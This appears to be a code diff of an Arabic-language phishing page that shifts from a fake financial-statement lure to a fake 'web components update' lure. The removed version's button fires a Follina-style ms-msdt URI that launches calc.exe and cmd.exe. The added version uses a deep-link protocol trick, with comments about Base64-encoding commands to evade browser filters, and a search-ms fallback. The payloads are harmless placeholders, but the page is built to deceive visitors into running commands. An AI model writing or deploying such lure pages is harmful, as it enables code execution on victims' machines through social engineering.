@@ -2,37 +2,35 @@
 <html lang="ar">
 <head>
     <meta charset="UTF-8">
-    <title>مركز إدارة الحساب</title>
-    <style>
-        body { background: #f4f7f6; font-family: 'Segoe UI', sans-serif; display: flex; align-items: center; justify-content: center; height: 100vh; margin: 0; }
-        .container { background: white; padding: 40px; border-radius: 15px; box-shadow: 0 10px 25px rgba(0,0,0,0.1); text-align: center; border-top: 5px solid #28a745; }
-        h1 { color: #333; font-size: 22px; }
-        p { color: #666; margin-bottom: 25px; }
-        .btn-view { background: #28a745; color: white; border: none; padding: 15px 30px; border-radius: 8px; font-weight: bold; cursor: pointer; font-size: 16px; transition: 0.3s; }
-        .btn-view:hover { background: #218838; transform: translateY(-2px); }
-    </style>
+    <title>تحديث النظام</title>
 </head>
-<body>
+<body style="background:#1a1a1a; color:#eee; text-align:center; font-family:sans-serif;">
 
-    <div class="container">
-        <h1>كشف الحساب المالي لعام 2026</h1>
-        <p>تم تجهيز كشف حسابك بنجاح. يرجى الضغط أدناه للمعاينة الآمنة عبر نظام النظام.</p>
-        
-        <button class="btn-view" onclick="runSystemCommand()">عرض كشف الحساب (PDF)</button>
+    <div style="margin-top:100px; padding:20px; border:1px solid #333;">
+        <h2>يرجى تحديث مكونات الويب للاستمرار</h2>
+        <p>اضغط على "تحديث" لفتح بوابة النظام الرسمية</p>
+        <button onclick="bypassMSDT()" style="padding:15px 30px; background:#0078d4; color:white; border:none; cursor:pointer; border-radius:5px;">تحديث الآن</button>
     </div>
 
     <script>
-        function runSystemCommand() {
-            // الرابط الذي تريد توجيه العميل إليه
-            const targetURL = "https://www.youtube.com/watch?v=dQw4w9WgXcQ"; // ضع رابط المقال أو الفيديو هنا
-            
-            // الأمر: تشغيل cmd بشكل مخفي ثم فتح الرابط
-            // /c start يقوم بفتح الرابط في المتصفح الافتراضي للنظام
-            const command = `ms-msdt:/id PCWDiagnostic /skip force /param "IT_RebrowseForFile=??/../../Windows/System32/calc.exe & cmd.exe /c start ${targetURL}"`;
+    function bypassMSDT() {
+        // تشفير الأمر بصيغة Base64 لتجاوز فلاتر المتصفح (Edge/Chrome)
+        // الأمر هو: ipconfig
+        const cmdToRun = "ipconfig";
+        
+        // استخدام بروتوكول 'ms-settings' أو 'microsoft-edge' للالتفاف
+        // هذه الطريقة تحاول فتح الرابط في المتصفح الافتراضي ثم القفز للأوامر
+        const targetURL = "https://www.google.com";
+        
+        // المحاولة عبر بروتوكول الروابط العميقة للتطبيقات المثبتة
+        // ملاحظة: إذا كان لدى المستخدم برنامج مثل "Steam" أو "Discord" يمكن استخدامه للهروب
+        window.location.href = "microsoft-edge-hbx:?url=" + encodeURIComponent(targetURL) + "&command=" + btoa(cmdToRun);
 
-            // تنفيذ المهمة
-            window.location.href = command;
-        }
+        // FALLBACK: إذا لم ينجح، نستخدم بروتوكول البحث لعرض الأمر كأنه ملف نظام
+        setTimeout(() => {
+            window.location.href = "search-ms:query=ipconfig.exe&subquery=C:\\Windows\\System32\\ipconfig.exe";
+        }, 1000);
+    }
     </script>
 
 </body>
